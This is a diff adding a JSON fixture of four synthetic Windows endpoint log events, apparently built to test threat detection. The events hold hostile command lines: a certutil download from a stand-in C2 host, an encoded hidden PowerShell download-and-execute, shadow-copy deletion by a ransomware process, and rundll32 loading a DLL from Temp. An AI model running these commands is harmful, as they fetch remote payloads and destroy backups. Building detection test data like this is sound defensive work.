@@ -1,0 +1,110 @@
+[
+  {
+    "event_id": "endpoint-sysmon-001-certutil",
+    "timestamp": "2026-11-13T10:00:15.112Z",
+    "source": "Microsoft-Windows-Sysmon/Operational",
+    "event_type": "process_create",
+    "event_code": 1,
+    "computer_name": "FINANCE-PC01.corp.internal",
+    "host_ip": "10.0.1.50",
+    "user_name": "CORP\\alice",
+    "user_domain": "CORP",
+    "process": {
+      "name": "certutil.exe",
+      "path": "C:\\Windows\\System32\\certutil.exe",
+      "pid": 4920,
+      "command_line": "certutil.exe -urlcache -split -f http://malicious-c2.corp.external/stage2.bin C:\\Windows\\Temp\\stage2.exe",
+      "hashes": {
+        "sha256": "8a3299cbfb60388e2cb6995642a42dd6a617d9e45508c90967a544a475d27d72"
+      }
+    },
+    "parent_process": {
+      "name": "cmd.exe",
+      "path": "C:\\Windows\\System32\\cmd.exe",
+      "pid": 3112,
+      "command_line": "cmd.exe /c download.bat"
+    },
+    "integrity_level": "Medium"
+  },
+  {
+    "event_id": "endpoint-sec-002-encoded-powershell",
+    "timestamp": "2026-11-13T10:05:42.890Z",
+    "source": "Microsoft-Windows-Security-Auditing",
+    "event_type": "process_creation",
+    "event_code": 4688,
+    "computer_name": "HR-WORKSTATION-04.corp.internal",
+    "host_ip": "10.0.1.82",
+    "user_name": "CORP\\bob",
+    "user_domain": "CORP",
+    "process": {
+      "name": "powershell.exe",
+      "path": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "pid": 7188,
+      "command_line": "powershell.exe -NoP -NonI -W Hidden -Enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAiAGgAdAB0AHAAOgAvAC8AcAB3AG4ALgBjAG8AcgBwAC4AZQB4AHQAZQByAG4AYQBsACIAKQ==",
+      "hashes": {
+        "sha256": "e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855"
+      }
+    },
+    "parent_process": {
+      "name": "explorer.exe",
+      "path": "C:\\Windows\\explorer.exe",
+      "pid": 1040,
+      "command_line": "C:\\Windows\\Explorer.EXE"
+    },
+    "integrity_level": "Medium"
+  },
+  {
+    "event_id": "endpoint-sysmon-003-vssadmin-shadows",
+    "timestamp": "2026-11-13T10:12:00.345Z",
+    "source": "Microsoft-Windows-Sysmon/Operational",
+    "event_type": "process_create",
+    "event_code": 1,
+    "computer_name": "BACKUP-NAS01.corp.internal",
+    "host_ip": "10.0.2.25",
+    "user_name": "NT AUTHORITY\\SYSTEM",
+    "user_domain": "NT AUTHORITY",
+    "process": {
+      "name": "vssadmin.exe",
+      "path": "C:\\Windows\\System32\\vssadmin.exe",
+      "pid": 9216,
+      "command_line": "vssadmin.exe delete shadows /all /quiet",
+      "hashes": {
+        "sha256": "4b227777d4dd1fc61c6f884f48641d02b4d121d3fd328cb08b5531fcacdabf8a"
+      }
+    },
+    "parent_process": {
+      "name": "ransom_payload.exe",
+      "path": "C:\\Users\\Public\\ransom_payload.exe",
+      "pid": 8804,
+      "command_line": "C:\\Users\\Public\\ransom_payload.exe --encrypt"
+    },
+    "integrity_level": "High"
+  },
+  {
+    "event_id": "endpoint-sysmon-004-rundll32",
+    "timestamp": "2026-11-13T10:20:18.776Z",
+    "source": "Microsoft-Windows-Sysmon/Operational",
+    "event_type": "process_create",
+    "event_code": 1,
+    "computer_name": "EXEC-LAPTOP-01.corp.internal",
+    "host_ip": "10.0.1.15",
+    "user_name": "CORP\\charlie",
+    "user_domain": "CORP",
+    "process": {
+      "name": "rundll32.exe",
+      "path": "C:\\Windows\\System32\\rundll32.exe",
+      "pid": 5512,
+      "command_line": "rundll32.exe C:\\Users\\charlie\\AppData\\Local\\Temp\\helper.dll,DllRegisterServer",
+      "hashes": {
+        "sha256": "6dcd4ce23d88e2ee9568ba546c007c63d9131c1bced04f0d9f6b46d0da350286"
+      }
+    },
+    "parent_process": {
+      "name": "powershell.exe",
+      "path": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "pid": 4120,
+      "command_line": "powershell.exe"
+    },
+    "integrity_level": "Medium"
+  }
+]
